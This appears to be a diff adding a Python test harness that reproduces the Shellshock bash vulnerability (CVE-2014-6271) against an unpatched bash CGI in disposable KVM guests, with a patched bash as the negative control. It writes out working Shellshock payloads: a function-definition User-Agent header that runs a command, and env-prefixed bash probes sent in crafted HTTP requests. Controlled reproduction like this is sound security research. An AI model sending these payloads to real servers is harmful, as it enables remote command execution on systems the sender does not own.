@@ -1,0 +1,339 @@
+#!/usr/bin/env python3
+"""Issue #213 (M3): beyond the pilot corpus — new scenario bundles under the
+SS-1..SS-7 selection protocol, executed end-to-end on real Linux/KVM
+hardware, Sovereign profile, with patched negative controls.
+
+P5 — CVE-2014-6271 (Shellshock): the in-guest httpd lane serves /cgi-bin/bash
+(ScriptAlias to the staged interpreter — the same ScriptAlias/ExecCGI contract
+the P2 lane ratcheted), and bash imports the CGI environment at startup, so a
+function-definition-shaped `User-Agent` (`() { :;}; cmd`) executes `cmd`
+inside the compromised service — the published CGI repro of the CVE (no
+vulhub env; PILOT_CANDIDATES P5). Vuln artifact: bash-4.3-base (the UNPATCHED 4.3 base release; the
+patch-level 4.3.25+ tarballs carry the bash43-025 fix and are refused,
+run 50591601139 diagnostic); control: bash-5.1.16. The command
+output/oracle is host-side (control-channel sentinel read), never a guest
+self-report.
+
+Requires scripts/kvm/build_p5_bash.py + build_p2_httpd.py and a disposable
+KVM host (root + SOVEREIGN_KVM_TEST_HOST=1). Absence of hardware is a
+failure, never a skip. A non-reproducing exploit records FAILED plus the
+recorded limitation.
+"""
+
+import hashlib
+import json
+from pathlib import Path
+import platform
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+
+import issue_010 as launch
+import issue_017
+import issue_212
+import build_p2_httpd
+import build_p5_bash
+from prepare import DEST
+
+# P5 — pre-declared transactions. The CGI interpreter (bash) imports the
+# request headers as environment variables; on the vulnerable build the
+# import itself executes the trailing command (CVE-2014-6271), so the
+# script body is irrelevant to the exploit and is kept minimal for the
+# positive control.
+P5_HTTPDAEMON_ON = (b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/httpd "
+                    b"-DFOREGROUND -f /etc/httpd.conf")
+P5_TCP_ON = b"tcp-on 8080"
+# Two serving shapes (issue_213, run 50589786377 diagnostic): the staged
+# static bash (bin/bash under the ScriptAlias) DOES execute as the CGI but
+# never relays its stdin as commands under this cgid lane ("End of script
+# output before headers: bash"), while busybox /bin/sh drives the body-as-
+# commands contract the P2 lane graded. The P5 exploit needs NO body at
+# all — the CVE fires at the bash startup import of the request headers,
+# before any stdin read — so the positive control rides /cgi-bin/sh (the
+# serving proof the M1-F2 rule requires) and the exploit transaction rides
+# /cgi-bin/bash with its hostile User-Agent and an empty body; its graded
+# oracle is the HOST-side control-channel sentinel, never bash's reply.
+# The trailing command runs under BASH, which has no busybox applet lookup —
+# the bare `id` of the P2 oracle shape is "command not found" there (runs
+# 50598311555/50602229195 diagnostics). The oracle re-enters via the staged
+# busybox sh, whose applet resolution serves /etc/sovereign-image.
+P5_EXPLOIT_UA = b"() { :;}; /bin/sh -c id>/scratch/rce-sentinel"
+P5_SH_PAYLOAD = (b'o=$(cat /etc/sovereign-image);'
+                 b'printf "Content-Type: text/plain\\r\\n\\r\\n%s" "$o"')
+MARKER_LINE = b"sovereign minimal image experiment v1"
+
+
+def bounded(name, body):
+    launch.require(len(body) <= issue_017.MAX_BODY,
+                   f"{name} transaction exceeds the MAX_BODY bound")
+    return body
+
+
+class P5Base(issue_212.ServiceBase):
+    SUFFIX = "p5"
+    daemon_on = P5_HTTPDAEMON_ON
+    tcp_on = P5_TCP_ON
+    # Positive control = the exact P2 /cgi-bin/sh transaction (proven shape):
+    # httpd + cgid + body-as-commands serving inside this guest. It proves
+    # the SERVICE is serving; bash's own stdin behavior is not the oracle.
+    probe_want = MARKER_LINE
+
+    probe = property(lambda self: b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                      + str(len(P5_SH_PAYLOAD)).encode() + b"\r\n\r\n" + P5_SH_PAYLOAD)
+
+
+
+class P5VulnerableTests(P5Base):
+    root_key = "bash-4.3-base"
+
+    def test_positive_control_serves_through_the_service(self):
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+        self.record("p5_positive_control", positive_control=True,
+                    note="the P2-proven /cgi-bin/sh contract serves the marker; "
+                         "the same service carries the bash ScriptAlias leg")
+
+    def test_user_agent_function_injection_writes_the_host_read_sentinel(self):
+        evidence = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            # Bounded in-guest diagnostic (ladder methodology): the sh CGI
+            # (body-as-commands) records what User-Agent a CGI interpreter
+            # actually SEES in its environment, so the selected sentinel
+            # distinguishes 'header never delivered to the CGI env' from
+            # 'delivery happened but the bash import never fired'. The
+            # payload-only-value UA keeps the transaction inside MAX_BODY;
+            # the run 50595430332 edition of this diagnostic carried an
+            # empty body (a self-negating probe — recorded honestly).
+            dump_body = b'echo -n "UA[$HTTP_USER_AGENT]">/scratch/rce-sentinel'
+            ua_dump = (b"POST /cgi-bin/sh HTTP/1.0\r\nUser-Agent: UAX\r\nContent-Length: "
+                       + str(len(dump_body)).encode() + b"\r\n\r\n" + dump_body)
+            self.exploit(instance, bounded("P5 UA env dump", ua_dump))
+            observed = self.sentinel(instance)
+            # Probe B bypasses httpd entirely: the sh CGI spawns bash with a
+            # crafted funcdef environment prefix and a FULL-PATH trailing
+            # command (the 50600318935 edition learned two things: `id` is
+            # not a guest PATH lookup — the P2 oracle shape never needed it —
+            # and this local build SEGVs while importing a funcdef env, so
+            # the trailing command never ran). The dump lands in a scratch
+            # file that a follow-up sh transaction copies into the graded
+            # sentinel, keeping every transaction inside MAX_BODY.
+            direct_body = (b"env 'B=() { :;}; /bin/cat /etc/sovereign-cgi'"
+                           b" /bin/bash>/scratch/dump 2>&1")
+            direct = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                      + str(len(direct_body)).encode() + b"\r\n\r\n" + direct_body)
+            self.exploit(instance, bounded("P5 direct bash probe", direct))
+            copy_body = b"cat /scratch/dump>/scratch/rce-sentinel"
+            copy = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                    + str(len(copy_body)).encode() + b"\r\n\r\n" + copy_body)
+            self.exploit(instance, bounded("P5 dump copy", copy))
+            direct_observed = self.sentinel(instance)
+            # Reset the scratch sentinel so the graded uid= offer is unambiguous.
+            rm_body = b"rm -f /scratch/rce-sentinel"
+            rm = (b"POST /cgi-bin/sh HTTP/1.0\r\nUser-Agent: R\r\nContent-Length: "
+                  + str(len(rm_body)).encode() + b"\r\n\r\n" + rm_body)
+            self.exploit(instance, bounded("P5 reset", rm))
+            self.assertEqual(self.sentinel(instance), b"")
+            body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
+                    + P5_EXPLOIT_UA + b"\r\n\r\n")
+            status, reply = self.exploit(instance, bounded("P5 UA injection", body))
+            sentinel = self.sentinel(instance)
+            self.assertTrue(sentinel.startswith(b"uid="),
+                            "the injected command never ran inside the service; "
+                            f"status {status!r} reply {reply[:160]!r} "
+                            f"sh-observed-UA {observed[:120]!r} "
+                            f"direct-bash {direct_observed[:120]!r}")
+            evidence.append(dict(principal=instance[1].principal,
+                                 status=status.decode(),
+                                 sentinel_uid=sentinel.decode()[:16],
+                                 sh_observed_ua=observed[:60].decode(),
+                                 direct_bash=direct_observed[:60].decode()))
+        self.record("p5_cve_2014_6271_rce",
+                    exploit_result="SUCCEEDED", evidence=evidence,
+                    note="bash env-import executes the injected command at "
+                         "interpreter startup (CVE-2014-6271); observed "
+                         "host-side via the control-channel sentinel; the "
+                         "CGI reply itself is not the oracle")
+
+
+class P5ControlTests(P5Base):
+    root_key = "bash-5.1.16"
+
+    def test_positive_control_serves_through_the_service_too(self):
+        self.enable(self.a)
+        self.record("p5_control_positive", positive_control=True)
+
+    def test_bash_side_direct_probe_does_not_execute_on_the_control(self):
+        # Fresh-review finding 2 (PR #325): a bash-side differential on the
+        # control leg. The direct env-prefixed probe proves which bash
+        # binary executes the funcdef trailing command — on the vulnerable
+        # leg it served the marker verbatim; the FIXED bash must not.
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            direct_body = (b"env 'B=() { :;}; /bin/cat /etc/sovereign-cgi'"
+                           b" /bin/bash>/scratch/dump 2>&1")
+            direct = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                      + str(len(direct_body)).encode() + b"\r\n\r\n" + direct_body)
+            self.exploit(instance, bounded("P5 ctl direct", direct))
+            copy_body = b"cat /scratch/dump>/scratch/rce-sentinel"
+            copy = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                    + str(len(copy_body)).encode() + b"\r\n\r\n" + copy_body)
+            self.exploit(instance, bounded("P5 ctl dump copy", copy))
+            observed = self.sentinel(instance)
+            self.assertNotIn(MARKER_LINE, observed,
+                             "the fixed bash must not execute the trailing command")
+            attempts = dict(principal=instance[1].principal,
+                            marker_absent=True)
+        self.record("p5_control_bash_direct_negative",
+                    exploit_result="FAILED",
+                    note="bash-side differential: same funcdef environment on "
+                         "bash-5.1.16 serves no marker",
+                    attempts=attempts)
+
+    def test_identical_transactions_do_not_reproduce(self):
+        attempts = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
+                    + P5_EXPLOIT_UA + b"\r\n\r\n")
+            status, reply = self.exploit(instance, bounded("P5 ctl", body))
+            # The identical transaction on the fixed interpreter: the import
+            # completes harmlessly and no sentinel may appear. The serving
+            # path is proven separately by the positive control above.
+            sentinel = self.sentinel(instance)
+            self.assertEqual(sentinel, b"",
+                             "no sentinel may exist on the patched control")
+            attempts.append(dict(principal=instance[1].principal,
+                                 status=status.decode(),
+                                 sentinel_written=False))
+        self.record("p5_patched_control_no_reproduction",
+                    exploit_result="FAILED",
+                    note="identity claim holds: same bytes, no reproduction "
+                         "on bash-5.1.16",
+                    attempts=len(attempts), evidence=attempts)
+
+
+def transaction_images_p5(key):
+    """Build httpd + bash for `key` and pack the P5 scenario image."""
+    build_p2_httpd.main("httpd-2.4.49")
+    httpd_report = issue_212.read_report(build_p2_httpd.REPORT)
+    if httpd_report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P5", artifact=key,
+                              replacement=httpd_report["outcome"],
+                              reason=httpd_report.get("reason", ""))))
+        return None, '', 0
+    build_p5_bash.main(key)
+    bash_report = issue_212.read_report(build_p5_bash.REPORT)
+    if bash_report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P5", artifact=key,
+                              replacement=bash_report["outcome"],
+                              reason=bash_report.get("reason", ""))))
+        return None, '', 0
+    busybox = launch.ASSETS / "image-busybox"
+    launch.require(busybox.is_file(), "the staged busybox is missing")
+    launch.require(httpd_report.get("library_paths"),
+                   "the httpd lane recorded no ldd closure")
+    bash_closure = bash_report.get("library_paths", {})
+    for name in bash_closure:
+        launch.require((DEST / f"bash-libs-{key}" / name).is_file(),
+                       f"the bash closure is incomplete: {name} is missing")
+    bash_staged = Path(bash_report["staged"])
+    launch.require(bash_staged.is_file(), f"the staged bash is missing: {bash_staged}")
+    # The guest-image builder refuses any bin/ payload that is not an ELF, and
+    # non-bin/ payloads pack 0o444 — so the CGI surface is the interpreter
+    # itself (bin/bash, the ScriptAlias target, reading the request body as
+    # commands, the exact P2 /cgi-bin/sh contract), never a text script.
+    payloads = issue_212.image_payloads(
+        ("etc/httpd.conf", str(DEST / "httpd-scenario.conf")),
+        ("bin/sh", str(busybox)),
+        ("bin/cat", str(busybox)),
+        ("bin/bash", str(bash_staged)),
+        ("etc/sovereign-cgi", issue_212.cgi_marker_file()),
+    )
+    manifest = dict(
+        interpreter=httpd_report["staged"],
+        libraries=[{"destination": f"lib/{name}",
+                    "source": httpd_report["library_paths"][name],
+                    "sha256": digest}
+                   for name, digest
+                   in httpd_report.get("libraries", {}).items()],
+        payloads=payloads,
+    )
+    manifest["interpreter_destination"] = "bin/httpd"
+    root = issue_212.pack_image("p5", key, bash_report, manifest)
+    # Fresh-review finding 1 (PR #325): the image carries two actors, so the
+    # bundle records BOTH digests under distinct names and binary_sha256 is
+    # the SCENARIO artifact (the CVE actor = bash), never the interpreter.
+    return (root, bash_report["binary_sha256"], len(manifest["payloads"]),
+            dict(httpd_binary_sha256=httpd_report["binary_sha256"],
+                 httpd_config_sha256=httpd_report["config_sha256"],
+                 bash_source_sha256=bash_report["source_sha256"]))
+
+
+
+
+CLASSES = [
+    (P5VulnerableTests, "bash-4.3-base", transaction_images_p5),
+    (P5ControlTests, "bash-5.1.16", transaction_images_p5),
+]
+
+
+def main():
+    launch.OUTPUT.mkdir(parents=True, exist_ok=True)
+    path = launch.OUTPUT / "issue213-report.json"
+    path.unlink(missing_ok=True)
+    launch.prerequisites()
+    launch.verify_assets()
+    if (platform.system(), platform.machine()) != ("Linux", "x86_64"):
+        raise RuntimeError("Linux x86_64 is required; records X-PLATFORM, never a skip")
+    for package in ("sovereign-guest-image", "sovereign-guest-bridge"):
+        subprocess.run(["cargo", "build", "--locked", "-p", package, "--bins"],
+                       cwd=launch.ROOT, check=True)
+    digests = {}
+    replacements = {}
+    plan = []
+    for scenario_class, key, builder in CLASSES:
+        root, sha, payload_count, extra = builder(key)
+        if root is None:
+            replacements[scenario_class.__name__] = dict(artifact=key,
+                                                         replacement="X-BUILD/IMPORT")
+            continue
+        digests[key] = dict(root=root.name, binary_sha256=sha,
+                            payload_count=payload_count, **extra)
+        plan.append(scenario_class)
+    results = {}
+    for scenario_class in plan:
+        names = [name for name in
+                 unittest.defaultTestLoader.getTestCaseNames(scenario_class)
+                 if name in vars(scenario_class)]
+        result = unittest.TextTestRunner(verbosity=2).run(
+            unittest.TestSuite(scenario_class(name) for name in names))
+        results[scenario_class.__name__] = result.wasSuccessful()
+    for name in replacements:
+        results[name] = "REPLACED"
+    report = dict(
+        commit=subprocess.check_output(["git", "rev-parse", "HEAD"], cwd=launch.ROOT,
+                                       text=True).strip(),
+        images=digests,
+        replaced_legs=replacements,
+        scenarios=results,
+        records=issue_017.OBSERVATIONS,
+        scope="controlled P5 reproduction in disposable KVM guests; no runtime "
+              "authority and no production admission claim",
+    )
+    path.write_text(json.dumps(report, indent=2) + "\n")
+    print(json.dumps(dict(images=digests, scenarios=results,
+                          replaced_legs=replacements)))
+    executed = [ok for name, ok in results.items() if ok != "REPLACED"]
+    return 0 if (executed and all(executed)) else 1
+
+
+if __name__ == "__main__":
+    sys.exit(main())
